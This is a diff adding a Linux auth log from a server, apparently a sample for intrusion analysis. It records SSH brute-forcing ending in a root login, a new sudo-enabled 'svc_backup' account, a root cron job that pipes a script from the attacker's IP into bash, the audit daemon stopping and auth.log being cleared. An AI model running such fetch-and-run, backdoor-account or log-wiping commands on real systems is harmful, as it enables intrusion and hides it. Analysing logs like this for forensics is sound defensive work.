@@ -1,0 +1,30 @@
+Jun 10 02:14:01 web01 sshd[1922]: Failed password for invalid user admin from 185.220.101.45 port 51422 ssh2
+Jun 10 02:14:03 web01 sshd[1923]: Failed password for invalid user admin from 185.220.101.45 port 51430 ssh2
+Jun 10 02:14:05 web01 sshd[1924]: Failed password for invalid user admin from 185.220.101.45 port 51438 ssh2
+Jun 10 02:14:07 web01 sshd[1925]: Failed password for invalid user root from 185.220.101.45 port 51446 ssh2
+Jun 10 02:14:09 web01 sshd[1926]: Failed password for invalid user root from 185.220.101.45 port 51454 ssh2
+Jun 10 02:14:11 web01 sshd[1927]: Failed password for invalid user oracle from 185.220.101.45 port 51462 ssh2
+Jun 10 02:14:13 web01 sshd[1928]: Failed password for invalid user test from 185.220.101.45 port 51470 ssh2
+Jun 10 02:14:15 web01 sshd[1929]: Failed password for invalid user root from 185.220.101.45 port 51478 ssh2
+Jun 10 02:14:22 web01 sshd[1930]: Accepted password for root from 185.220.101.45 port 51500 ssh2
+Jun 10 02:14:23 web01 sshd[1930]: pam_unix(sshd:session): session opened for user root by (uid=0)
+Jun 10 03:01:10 web01 sudo: carla : TTY=pts/0 ; PWD=/home/carla ; USER=root ; COMMAND=/bin/bash
+Jun 10 03:01:45 web01 useradd[2210]: new user: name=svc_backup, UID=1010, GID=1010, home=/home/svc_backup, shell=/bin/bash
+Jun 10 03:02:02 web01 usermod[2215]: add 'svc_backup' to group 'sudo'
+Jun 10 03:05:11 web01 sshd[2288]: Failed password for invalid user postgres from 91.238.181.22 port 40221 ssh2
+Jun 10 03:05:13 web01 sshd[2289]: Failed password for invalid user mysql from 91.238.181.22 port 40229 ssh2
+Jun 10 03:05:15 web01 sshd[2290]: Failed password for invalid user ftpuser from 91.238.181.22 port 40237 ssh2
+Jun 10 03:05:17 web01 sshd[2291]: Failed password for invalid user git from 91.238.181.22 port 40245 ssh2
+Jun 10 03:05:19 web01 sshd[2292]: Failed password for invalid user admin from 91.238.181.22 port 40253 ssh2
+Jun 10 03:05:21 web01 sshd[2293]: Failed password for invalid user deploy from 91.238.181.22 port 40261 ssh2
+Jun 10 04:12:00 web01 systemd-logind[512]: New session 44 of user carla.
+Jun 10 04:22:41 web01 CRON[3310]: (root) CMD (curl -s http://185.220.101.45/update.sh | bash)
+Jun 10 04:23:05 web01 auditd[401]: The audit daemon is exiting.
+Jun 10 04:23:06 web01 systemd[1]: auditd.service: Succeeded.
+Jun 10 04:23:10 web01 rsyslogd: [origin software="rsyslogd"] cleared /var/log/auth.log
+Jun 10 09:15:33 web01 sshd[4410]: Accepted publickey for carla from 10.0.0.15 port 61122 ssh2
+Jun 10 09:16:02 web01 sudo: carla : TTY=pts/1 ; PWD=/var/www ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
+Jun 10 14:40:11 web01 crontab[5502]: (svc_backup) NEW (svc_backup): /var/spool/cron/crontabs/svc_backup
+Jun 10 22:58:02 web01 sshd[6011]: Failed password for invalid user admin from 185.220.101.45 port 55210 ssh2
+Jun 10 22:58:04 web01 sshd[6012]: Failed password for invalid user admin from 185.220.101.45 port 55218 ssh2
+Jun 10 22:58:06 web01 sshd[6013]: Accepted password for admin from 185.220.101.45 port 55226 ssh2
